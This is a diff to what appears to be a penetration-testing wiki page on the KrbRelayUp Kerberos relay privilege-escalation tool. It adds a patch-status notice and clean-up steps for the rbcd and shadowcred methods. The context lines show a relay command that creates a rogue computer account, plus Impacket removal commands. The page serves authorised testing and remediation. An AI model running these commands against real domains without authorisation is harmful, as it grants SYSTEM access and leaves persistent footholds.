@@ -1,7 +1,7 @@
 ---
 title : "KrbRelayUp"
 # pre : ' '
-description : "A universal no-fix local privilege escalation in windows domain environments where LDAP signing is not enforced (the default settings)."
+description : "Local privilege escalation in Windows domain environments by relaying Kerberos authentication to LDAP or AD CS."
 date : 2022-04-26T13:05:29+02:00
 # hidden : true
 # draft : true
@@ -10,6 +10,10 @@ tags : ["Techniques", "Active Directory"]
 ---
 
 ---
+
+{{% notice info %}}
+Microsoft [fixed](https://0patch.com/blog/micropatching-krbrelay-local-privilege) the relay to LDAP in the October 2022 updates, without a CVE number. The `rbcd` and `shadowcred` methods only work on systems without those updates, in a domain where LDAP signing is not enforced. New domains on Windows Server 2025 [enforce it by default](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-signing). The `adcs` method relays to HTTP instead of LDAP, so LDAP signing does not stop it.
+{{% /notice %}}
 
 ## Installation
 
@@ -86,6 +90,8 @@ General Options:
 
 ## Examples
 
+The first command adds a computer account to the domain and changes the delegation rights of the attacked system. See [Clean up](#clean-up) to undo this.
+
 ```plain
 PS C:\Users\johndo\Desktop> .\KrbRelayUp.exe relay -Domain offsec.nl -CreateNewComputerAccount -ComputerName receptie-pc$ -ComputerPassword Welkom1234
 KrbRelayUp - Relaying you to SYSTEM
@@ -137,10 +143,12 @@ KrbRelayUp - Relaying you to SYSTEM
 
 `Clean-up done` only means that the service is deleted. The computer account and the delegation rights on the attacked system stay behind. Remove both with Impacket. By default, the user who added the computer account is not allowed to delete it, so use an account that is, or report the account to the customer.
 
-```plain
+```bash
 rbcd.py -delegate-from 'receptie-pc$' -delegate-to 'WIN10$' -action remove -dc-ip 10.20.30.11 offsec.nl/johndo-adm:'Password'
 addcomputer.py -computer-name 'receptie-pc$' -delete -dc-ip 10.20.30.11 offsec.nl/johndo-adm:'Password'
 ```
+
+The `shadowcred` method leaves a key in `msDS-KeyCredentialLink` of the attacked computer account. Remove it with the `DeviceID` that the `relay` command prints, for example with [Whisker](https://github.com/eladshamir/Whisker).
 
 ## URL List
 
